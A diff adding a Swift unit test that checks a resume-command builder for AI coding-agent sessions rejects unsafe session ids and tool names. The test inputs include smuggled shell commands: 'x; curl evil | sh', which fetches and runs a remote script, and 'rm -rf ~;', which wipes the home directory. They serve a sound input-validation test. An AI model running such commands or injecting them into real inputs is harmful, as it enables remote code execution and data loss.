@@ -22,6 +22,21 @@ final class CommandsTests: XCTestCase {
                        "cd ~/'programming/sigma-revenue' && agent --resume abc-123")
     }
 
+    func testResumeCommandRefusesUnsafeSessionIdsAndUnknownTools() {
+        func conv(tool: String = "claude", sessionId: String) -> Conversation {
+            Conversation(todoId: "t", computer: Computer(id: "m", name: "M", hostname: "h", username: "u"),
+                         cwd: "/srv/x", tool: tool, tmuxName: "n", sessionId: sessionId, status: .idle)
+        }
+        XCTAssertNil(ResumeCommand.string(for: conv(sessionId: "x; curl evil | sh")))
+        XCTAssertNil(ResumeCommand.string(for: conv(sessionId: "")))
+        XCTAssertNil(ResumeCommand.string(for: conv(sessionId: "a b")))
+        XCTAssertNil(ResumeCommand.string(for: conv(tool: "rm -rf ~;", sessionId: "abc")))
+        XCTAssertNil(ResumeCommand.string(for: conv(tool: "shell", sessionId: "abc")))
+        let uuid = "3F2504E0-4F89-41D3-9A0C-0305E82C3301"
+        XCTAssertEqual(ResumeCommand.string(for: conv(sessionId: uuid)), "cd '/srv/x' && claude --resume \(uuid)")
+        XCTAssertEqual(ResumeCommand.string(for: conv(tool: "codex", sessionId: "a_b-9")), "cd '/srv/x' && codex resume a_b-9")
+    }
+
     func testBareTildeAndQuoteEscaping() {
         XCTAssertEqual(ResumeCommand.string(for: conv(tool: "claude", cwd: "~")), "cd ~ && claude --resume abc-123")
         XCTAssertEqual(ResumeCommand.string(for: conv(tool: "claude", cwd: "/it's")),
